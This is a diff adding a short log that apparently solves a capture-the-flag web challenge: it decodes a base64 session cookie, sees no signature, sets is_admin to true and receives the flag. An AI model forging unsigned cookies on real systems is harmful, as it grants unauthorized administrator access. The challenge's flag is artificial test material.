@@ -1,0 +1,7 @@
+    cookie: eyJ1c2VyIjogImd1ZXN0IiwgImlzX2FkbWluIjogZmFsc2V9
+[*] Looks like base64 (A-Z a-z 0-9 + / =). Decode it
+    decoded: {'user': 'guest', 'is_admin': False}
+[*] No signature or MAC appended -> server cannot detect edits. Set is_admin=true
+    forged: eyJ1c2VyIjogImd1ZXN0IiwgImlzX2FkbWluIjogdHJ1ZX0=
+    response: Welcome admin guest: FLAG{unsigned_cookies_are_suggestions}
+[+] FLAG: FLAG{unsigned_cookies_are_suggestions}
